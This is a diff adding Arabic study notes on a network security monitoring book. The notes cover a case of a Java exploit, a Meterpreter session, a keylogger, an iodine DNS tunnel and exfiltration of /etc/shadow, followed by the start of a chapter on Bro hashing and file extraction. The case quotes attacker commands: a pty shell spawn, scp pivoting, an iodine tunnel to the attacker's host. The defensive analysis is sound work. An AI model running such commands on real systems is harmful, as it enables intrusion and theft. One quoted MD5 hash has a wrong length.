@@ -1,0 +1,120 @@
+##335
+بيبدأ بتليفون
+##336
+فريق Vivian's Pets بياخد مكالمة من مستخدمة. كانت بتدور على Twitter عن ذكر username بتاعها ولقت tweet من حساب مش تعرفه، <em>Callbackpnsm</em>، بيدكر "updates to our health care plan" مع link لموقع فيه <em>healthcarenews</em> في الـ address. لصقت الـ link في Firefox. بتفتكر prompt عن تركيب Java، وبعدين صفحة فاضية.
+##337
+ده كل الدليل الأولي، ويستاهل تلاحظ قد إيه هو بيقولك أصلاً: link مش مطلوب، وJava prompt، ومفيش حاجة على الشاشة. الـ Java في المتصفح كانت، لسنين، أضمن طريقة تحوّل زيارة لتنفيذ code.
+##338
+ELSA الأول: الـ address ده عمل إيه
+##339
+الـ analyst بيدوّر في ELSA على الـ address ال في الـ tweet، 203.0.113.15، بنافذة وقت بتبدأ قبل المكالمة. ELSA بيبلّغ عن 244 record وبيعرض الأقدم الأول. الـ alerts مش خفية: <em>malicious Java applet</em>، و<em>Vulnerable Java Version 1.7.x Detected</em>، و<em>0day JRE 17 metasploit Exploit Class</em>. والـ records كمان بتسمّي الضحية: 172.16.0.37.
+##340
+بدل ما يتنقل في 244 record صفحة صفحة، بيستخدم field summary بتاع ELSA: يدوس على عنصر <code>program</code> فيجمّع ELSA الـ records حسب أنهي أداة أنتجتها. Snort هو الغالب، مع 2 Bro HTTP records و 1 Bro connection record.
+##341
+الـ HTTP log
+##342
+طلبين: واحد لصفحة healthcarenews، وواحد لـ <code>healthcarenews/Exploit.jar.pack.gz</code>، وال اسمه بيقول إنه Java archive مضغوط. الـ <strong>JAR</strong> هو برنامج Java متحطوط في file واحد.
+##343
+ملخص الـ alerts
+##344
+الدوس على link الـ signature بيجمّع Snort alerts بالاسم، وفيهم Meterpreter <code>core_channel</code> و<code>stdapi</code> messages مع Command Request وCommand Response.
+##345
+فحص الـ scope
+##346
+التجميع بالـ source والـ destination address بيوري 2 addresss بس في الـ record set كله: بتاع المهاجم وبتاع الضحية. الـ address ده ملمسش أي حاجة تانية.
+##347
+أسامي الـ alerts دي محتاجة تفكيك. <strong>Metasploit</strong> هو framework استغلال مجاني؛ و<strong>Meterpreter</strong> هو الـ payload بتاعه للتحكم عن بعد، الـ code ال بيشتغل على الضحية بعد الاختراق ويدّي المهاجم console. والـ <code>core_channel</code> و<code>stdapi</code> هما أوامر Meterpreter الداخلية وstandard API بتاعه: Command Request من المهاجم وCommand Response من الضحية هي صوت جهاز بيتساق.
+##348
+تتبع الضحية لجهاز تاني
+##349
+بعدين بيلف الـ query ويبحث عن الضحية، 172.16.0.37، مجمّع بالـ program. الـ alerts هناك مملة (package management، غالباً updates)، بس ملخص الـ destination مش ممل: 5 connections لـ 10.0.0.99، وهو address داخلي. الدوس على الـ address ده بيوري 3 SSH connections من الضحية لـ 10.0.0.9، اتنين منهم بيظهروا كمان كـ "heuristic detections" في <code>notice.log</code> بتاع Bro. (الـ SSH هو protocol الـ remote login المشفّر؛ والـ <code>scp</code>، ال هيتذكر بعدين، بينسخ files عليه.)
+##350
+الـ query على 10.0.0.9 بدوره بيوري 121 Snort alert و 23 connection record و 18 DNS record و 2 notices و 1 HTTP record، وكله شكله package management. فيا إما الحالة صغيرة، يا إما الـ sensor مش شايف كل حاجة.
+##351
+لما الـ sensor نفسه يبقى هو المشكلة
+##352
+السؤال ده ليه فحص، وهو من أنفع حاجات في الكتاب. Bro بيحتفظ بـ <code>capture_loss.log</code> بيبلّغ عن قد إيه traffic فشل يعالجه. في الحالة دي interface واحدة بتقول <code>89.977%</code> ضايع في نافذة 15 دقيقة. Bro كان بيوقع 9 packets من كل 10، وتقريباً أكيد لأنه خلصت الـ memory وهو بيحاول يفحص 2 segments مشغولين على جهاز واحد.
+##353
+عشان كده الـ NSM بيجمّع كذا نوع داتا. Netsniff-ng كان بيكتب الـ packets على الـ disk على طول من غير ما يفحصها، فالـ full content كان سليم حتى وBro كان أعمى. الـ analyst بياخد الـ pcap ده (163 MB) ويشغّل Bro عليه تاني: <code>bro -r snort.log.1363441680</code>. Offline، Bro عنده وقت يعالج كل حاجة، وبيعمل مجموعة logs جديدة. واحد منهم <code>dns.log</code> بحجم 44 MB، وده رقم سخيف لـ capture حجمها 163 MB، والسخيف هو بالظبط ال عايز تبص عليه.
+##354
+tunnel مخبّي في DNS
+##355
+بقراية الـ log بإيده، النمط بيبان. الاستعلام العادي بيطلب A record: هاتلي الـ address بتاع daisy.ubuntu.com. وبعدين، من 10.0.0.99 لـ 203.0.113.8، بتيجي queries لأسامي زي <code>labhl2pekjmnzoaoteostk4ms4xfhzma.practicalnsm.com</code>، بـ query type NULL، وال ملهاش غرض شرعي في اليوم العادي، ومعاها labels طويلة عشوائية. الـ entries ال بعدها شايلة garbage binary في الـ hostname نفسه.
+##356
+ده <strong>covert channel</strong>: المتسلل بيبعت داتا جوه DNS queries. بطيء، لأن الـ hostname بيشيل bytes محدودة، بس بيشتغل في أي مكان تقريباً، لأن قفل الـ DNS بيكسّر الـ network. الـ log ده فيه أكتر من 65,000 record زي ده. (الأداة ال بتعمل ده، زي ما القسم الجاي هيوري، هي <strong>Iodine</strong>، ال بتلف tunnel جوه DNS عشان الطرفين يتكلموا في ال شكله name resolution.)
+##357
+4 addresses بقوا مهمين: 172.16.0.37 (اللابتوب، wireless)، و 10.0.0.99 (الجهاز الداخلي)، و 203.0.113.15 و 203.0.113.8 (نظامين المتسلل).
+##358
+قراية الـ command channel
+##359
+تجميع records المهاجم بالـ destination port بيوري 2 ports بارزين: 54056، ال Snort alerts بتربطه بـ Meterpreter، و 4444، الـ port الافتراضي لـ handler بتاع Metasploit. Argus session data بتحسم التسلسل: 3 connections من اللابتوب لـ 203.0.113.15 على port 8080 (الـ web server ال بيخدم صفحة healthcare المزيفة)، وبعدين session واحدة من port 54056 بتاع اللابتوب لـ 203.0.113.15 على port 4444 شايلة 834 KB. اللابتوب نادى برّه، وبعدين عمل محادثة طويلة.
+##360
+بعدين بيطلب من CapMe transcript لـ session port 4444 دي. حجمه 642 KB وهو binary، لأن Meterpreter مش protocol نصي، بس الـ strings مقروءة وبيحكوا القصة بالترتيب: الـ payload بيعرّف نفسه، و<code>sysinfo</code> بترجّع الـ host <code>wirubu32</code> والـ kernel <code>Linux 3.5.0-25-generic (i386)</code>، و<code>desktop_screenshot</code> بترجّع JFIF header (صورة JPEG، يعني screenshot لشاشة المستخدم)، و<code>net_config_get_interfaces</code> و<code>get_routes</code> بيرسموا الـ network، و<code>getwd</code> بترجّع <code>/home/ubu32</code>.
+##361
+بعدين الجزء المهم: <code>keylog.sh</code>. الـ script باين في الـ transcript، وهو <strong>keylogger</strong>، برنامج بيسجّل كل ضغطة key. بيسرد أجهزة الـ input بـ <code>xinput</code>، وبيعمل map للـ keyboard بـ <code>xmodmap</code>، وبيضيف الـ keystrokes المسجّلة على <code>/tmp/.xkey.log</code>، وبيقول للمتسلل يجيب الـ file ده بأمر download بتاع Meterpreter. بعدين بيخبّي الـ script بنقله لمجلد <code>.pulse</code>، وبيخليه executable بـ <code>chmod</code>، وبيشغّله.
+##362
+بعدين الـ payload بيستقبل <code>iodine_0.6.0~rc1-7_i386.deb</code>، package Debian لأداة tunnel الـ DNS. (الـ <code>.deb</code> هو format التركيب بتاع Debian؛ و<code>dpkg -i</code> بيركّبه.) وبعدين حركة ذكية: <code>python -c 'import pty;pty.spawn("/bin/bash")'</code> بتدّيه shell تفاعلي حقيقي، لأن shell بتاع Meterpreter نفسه مبيعرفش يجاوب password prompt، وهو على وشك يحتاج واحدة.
+##363
+السبب بيظهر على طول: <code>scp iodine_0.6.0~rc1-7_i386.deb ubu32@10.0.0.99:/tmp</code>. بينسخ أداة الـ tunnel للجهاز الداخلي كـ user <code>ubu32</code>. ده ميقدرش يعمله إلا بـ password الـ user ده، وكان عنده keylogger شغال.
+##364
+Stage 2: root على الجهاز التاني، وtunnel للخارج
+##365
+بيعمل login بـ SSH، ويشغّل <code>sudo bash</code>، والـ transcript بيوري الـ password المكتوبة: <code>wonderubu</code>. دلوقتي root. الـ <code>dpkg -i</code> بيركّب Iodine، وبيشغّله: <code>iodine -r 203.0.113.8 practicalnsm.com</code>، موجّه الـ client لـ server بتاعه هو ومستخدم الـ domain ده لـ traffic الـ DNS. الـ server بيرد بـ <code>Server tunnel IP is 10.10.0.1</code>، و<code>ping</code> لـ 10.10.0.1 بينجح، فالـ tunnel شغال: الطرفين بقى عندهم مسار IP خاص، محمول جوه DNS.
+##366
+جوه الـ tunnel ده بيقرا <code>/etc/shadow</code> (الـ password hashes)، وبينسخه بـ <code>scp</code> لـ <code>raybourque@10.10.0.1</code>، وبعدين بيكتب directory listing recursive كامل للـ disk في <code>intubu32.ls-alR.txt</code> وبينسخه هو كمان. (الـ transcript بيوري حتى سطر التقدم بنمط FTP والـ password <code>Bru1ns</code>، وهو حساب المتسلل نفسه على server بتاعه.)
+##367
+Stage 1 هو اللابتوب والـ Java exploit. وStage 2 هو الـ pivot بـ password مسروقة، والـ exfiltration جوه DNS tunnel firewall عادي بيعديها وهو مبسوط.
+##368
+الحالة دي بتعلّم إيه
+##369
+أدلة الـ network جاوبت أغلب الأسئلة، وبتوري كمان فين أدلة الـ network بتوقف. الـ C2 channel كان غير مشفّر بالصدفة، فالـ transcript اتقرا. لو المتسلل كان لفّه في TLS، الفريق كان هيعرف إن محادثة حصلت ومش هيعرف عنها حاجة تقريباً. دي الحجة إن يكون عندك تحقيق host-based كمان.
+##370
+وبتوري كمان فشلين مش بتوع المتسلل: sensor متحددة الحجم لـ segment واحدة اتطلب منها تراقب اتنين فوقّعت 9 أعشار الـ traffic، وأداة الـ capture الغبية هي ال نجّت الموقف. وبتنتهي بغلطة المتسلل نفسه: بعد ساعات، الحساب عمل tweet بتريّقة مع screenshot لـ desktop الضحية، وده نوع فشل operational security ال بيساعد تعرّف الـ actor.
+##371
+Chapter 12 &middot; صفحة 263
+##372
+توسيع SO: hashes وextraction وintelligence من برّه
+##373
+Security Onion حزمة: مجموعة أدوات معروفة بـ configuration معروف، بتتركّب مرة. الـ <strong>Extending</strong> معناه تخلي الحزمة دي تعمل شغل مش بتعمله من أول ما تتركّب. الفصل ده بيمشي في 4 طرق، وكل واحدة بتجاوب سؤال مختلف الـ analyst بيسأله في وسط الحالة.
+##374
+الـ file ده إيه؟
+##375
+Bro بيحسب أصلاً <strong>MD5 hash</strong> لكل Windows executable بيتنزّل عن طريق HTTP. خد الـ hash ده لـ VirusTotal وتعرف الـ file إيه من غير ما تلمسه أصلاً.
+##376
+هاتلي الـ file نفسه
+##377
+اظبط Bro عشان <strong>يستخرج</strong> الـ binary من الـ traffic ويكتبه على الـ disk، فيتقدر تحلله أو تشغّله في sandbox أو تحتفظ بيه كدليل.
+##378
+ده معروف إنه وحش أصلاً؟
+##379
+حمّل intelligence من برّه كـ <strong>module</strong> في Bro: indicators بتاعة Mandiant APT1 تبقى alerts على sensor بتاعك.
+##380
+محركات الحماية بتفكر إيه؟
+##381
+<strong>Malware Hash Registry</strong> بتاع Team Cymru، وSO بيعمل عليه query أوتوماتيك لكل hash Bro بيحسبه.
+##382
+الـ hash إيه، وليه هو المقبض المفيد
+##383
+الـ <strong>hash</strong> (هنا <strong>MD5</strong>) دالة بتاخد أي كمية داتا وترجّع بصمة قصيرة ثابتة الطول: 128 bit، مكتوبة كـ 32 حرف <strong>hexadecimal</strong>، وده base 16 ببساطة، يعني أرقام والحروف من a لـ f. 3 خصائص هي ال بتشتغل. نفس الـ input بيدّي دايماً نفس الـ output. والـ input المختلف تقريباً عمره ما بيدّي نفس الـ output. ومتقدرش ترجع بالعكس من البصمة للـ file.
+##384
+للمراقبة، ده بيدّيك طريقة تتكلم عن file من غير ما تحرّكه. بتقارن binary متزّل بـ database بإنك تبعت 32 حرف بدل نص ميجا من malware، والمقارنة بتفضل شغالة حتى لو الـ file اتغيّر اسمه، لأن الاسم label حد اختاره والـ hash هو المحتوى نفسه. الفرق ده هو موضوع القسم الجاي.
+##385
+Bro بيعمل hash للتنزيلات من غير ما تطلب
+##386
+افتراضياً، Bro على SO بيسجّل MD5 للـ Windows executables ال بتتنزّل عن طريق HTTP في مكانين: field الـ <code>md5</code> في <code>http.log</code>، وnotice في <code>notice.log</code> من نوع <code>HTTP::MD5</code>. مفيش حاجة محتاجة تظبيط. شغل الـ analyst إنه يعرف إن الـ field موجود ويستخدمه.
+##387
+مثال الكتاب هو Firefox installer المؤلف نزّله وهو بيجرّب. Bro سجّل الـ hash <code>1e39efe30b02fd196b10785b49e23913b</code>، وهو بعته لـ <strong>VirusTotal</strong>، خدمة مجانية بتدوّر على file أو hash في محركات antivirus كتير وبتقولك أنهي منهم بيعتبره وحش. VirusTotal رجّع تاريخ أول ظهور للـ file، وتاريخ آخر ظهور، والأسامي ال اترفع بيها: <code>Firefox_Setup_20.0.1.exe</code> و<code>7zS.sfx.exe</code> و<code>file-5362262_exe</code> وغيرهم.
+##388
+القايمة دي هي الدرس. بعض الأسامي دي هي الـ installer الحقيقي؛ وتانيين هو شكل نفس الـ bytes لما عدّت على صفحة تنزيل حد تاني أو mail gateway. hash واحد، أسامي كتير. البحث بالـ filename كان هيلاقي كام واحد ويفوّت الباقي.
+##389
+وهو أمين كمان عن الحد: البحث بـ hash بيقولك الناس التانية استنتجت إيه عن file، مش الـ file بيعمل إيه. عشان ده محتاج الـ file نفسه، وده الخطوة الجاية.
+##390
+تحتفظ بالـ binary: الـ extraction
+##391
+الـ <strong>Extraction</strong> معناه Bro بيعيد تجميع file متزّل من الـ packets وبيكتبه على الـ disk. الفصل بيظبطها في 3 حركات، وكل واحدة تستاهل تفهمها، لأن ده شكل تغيير NSM sensor على الحقيقة.
+##392
+أولاً، اعمل مكان تروح فيه الـ files: <code>sudo mkdir -p /nsm/bro/extracted/http/ /nsm/bro/extracted/ftp/</code>. تانياً، اعمل backup للـ policy file ال على وشك تعدّله، باسم <code>local.bro.orig</code>. تالتاً، ضيف 4 سطور في آخر <code>/opt/bro/share/bro/site/local.bro</code>.
+##393
+الـ file ده <strong>policy script</strong>، مكتوب بلغة برمجة الـ network بتاعة Bro. القاعدة إنك تسيب scripts Bro ال جاية معاه في حالها وتحط تعديلاتك في الـ site file ده، عشان ترقية متمسحش شغلك في صمت وتقدر دايماً تعمل diff لل ال غيّرته.
+##394
+أنهي files
